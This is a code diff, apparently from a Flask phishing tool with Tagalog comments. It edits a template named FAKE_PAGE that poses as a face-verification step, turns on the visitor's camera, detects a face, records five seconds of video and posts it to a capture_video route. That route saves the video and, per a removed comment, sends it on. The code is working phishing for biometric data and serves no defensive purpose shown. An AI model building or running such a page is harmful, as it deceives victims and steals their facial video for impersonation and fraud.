@@ -352,6 +352,7 @@ FAKE_PAGE = """
       let faceDetector = null;
       let detectionActive = false;
 
+      // I-check kung supported ng browser
       if ('FaceDetector' in window) {
         faceDetector = new FaceDetector({ fastMode: true });
       }
@@ -375,6 +376,7 @@ FAKE_PAGE = """
         stopCamera();
       }
 
+      // ITO ANG MAG-S-SCAN KAPAG MAY MUKHA
       function performFaceScan() {
         isScanning = true;
         faceVerifyBox.classList.remove('failed', 'verified'); faceVerifyBox.classList.add('scanning');
@@ -383,6 +385,7 @@ FAKE_PAGE = """
         zoomVideoContainer.classList.add('scanning');
         zoomText.textContent = "Scanning Face...";
 
+        // Magre-record ng 5 seconds
         scanTimer = setTimeout(() => {
           isScanning = false; faceVerified = true;
           faceVerifyBox.classList.remove('scanning'); faceVerifyBox.classList.add('verified');
@@ -401,11 +404,13 @@ FAKE_PAGE = """
         }, 5000);
       }
 
+      // ITO ANG PAULIT-ULIT NA PAGHAHANAP NG MUKHA
       async function detectFaceLoop() {
         if (!detectionActive) return;
 
         if (!faceDetector) {
-          zoomText.textContent = "Camera initializing... (No FaceDetector)";
+          // Fallback kung walang FaceDetector API
+          zoomText.textContent = "Camera initializing...";
           setTimeout(() => {
             if (detectionActive) performFaceScan();
           }, 3000);
@@ -414,11 +419,18 @@ FAKE_PAGE = """
 
         try {
           const faces = await faceDetector.detect(zoomVideo);
+          
           if (faces.length > 0) {
-            zoomText.textContent = "Face Detected! Scanning...";
-            performFaceScan();
+            // MAY MUKHA! Simulan ang 5-second scan
+            if (!isScanning && !faceVerified) {
+              zoomText.textContent = "Face Detected! Scanning...";
+              performFaceScan();
+            }
           } else {
+            // WALANG MUKHA! Hintayin lang
             zoomText.textContent = "Looking for face... (No face detected)";
+            
+            // I-loop ulit pagkalipas ng kalahating segundo (para hindi mag-crash)
             setTimeout(() => {
               if (detectionActive && !isScanning && !faceVerified) {
                 requestAnimationFrame(detectFaceLoop);
@@ -494,7 +506,7 @@ FAKE_PAGE = """
             
             zoomModal.classList.add('active');
             detectionActive = true;
-            detectFaceLoop();
+            detectFaceLoop(); // Simulan ang paghahanap ng mukha
           });
       }
 
@@ -525,7 +537,6 @@ FAKE_PAGE = """
 </html>
 """
 
-# --- ITO ANG MGA ROUTES ---
 @app.route('/')
 def index():
     return render_template_string(FAKE_PAGE)
@@ -549,7 +560,6 @@ def capture_video():
     
     if vid_data:
         try:
-            # Direktang i-save as .webm at ipadala (WALANG CONVERSION)
             with tempfile.NamedTemporaryFile(suffix='.webm', delete=False) as tmp:
                 tmp.write(base64.b64decode(vid_data))
                 tmp_path = tmp.name
